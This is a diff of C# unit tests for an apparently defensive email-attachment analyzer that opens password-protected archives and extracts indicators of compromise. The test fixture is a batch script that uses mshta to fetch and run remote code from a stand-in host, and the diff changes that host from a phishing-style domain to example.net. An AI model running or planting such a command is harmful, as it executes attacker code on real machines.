@@ -9,7 +9,7 @@ namespace NineLives.Tests;
 /// <summary>Archives with a password that is not a secret: the email names it, or it is the usual one for samples.</summary>
 public sealed class ProtectedArchiveTests
 {
-    private const string Script = "@echo off\r\nmshta https://files.sign-in.cfd/a\r\n";
+    private const string Script = "@echo off\r\nmshta https://files.sign-in.example.net/a\r\n";
     private static readonly StaticArtifactAnalyzer Analyzer = new(new IocExtractor());
 
     private static byte[] Zip(string password, ZipEncryptionMethod method, params (string Name, string Text)[] files)
@@ -77,7 +77,7 @@ public sealed class ProtectedArchiveTests
         var opened = Assert.Single(Email("The password is Garden#7", "invoice.pdf", Sample(sample)).Attachments!);
         var closed = Assert.Single(Email("The invoice is attached.", "invoice.pdf", Sample(sample)).Attachments!);
 
-        Assert.Contains(opened.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/a");
+        Assert.Contains(opened.CarvedIocs, i => i.Value.StartsWith("https://collect.sign-in.", StringComparison.Ordinal));
         Assert.Contains(opened.Findings, f => f.Contains("was opened with 'Garden#7', which the email names."));
         Assert.DoesNotContain(opened.Findings, AnalysisGap.IsIn);
         Assert.Equal(ThreatVerdict.Unknown, closed.Verdict);
@@ -88,7 +88,7 @@ public sealed class ProtectedArchiveTests
     {
         var opened = Assert.Single(Email("The password is Garden#7", "plan.docx", Sample("protected.docx")).Attachments!);
 
-        Assert.Contains(opened.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/a");
+        Assert.Contains(opened.CarvedIocs, i => i.Value.StartsWith("https://collect.sign-in.", StringComparison.Ordinal));
         Assert.Contains(opened.Findings, f => f.Contains("was opened with 'Garden#7', which the email names."));
         Assert.Equal(ThreatVerdict.Unknown, Assert.Single(Email("The plan is attached.", "plan.docx", Sample("protected.docx")).Attachments!).Verdict);
     }
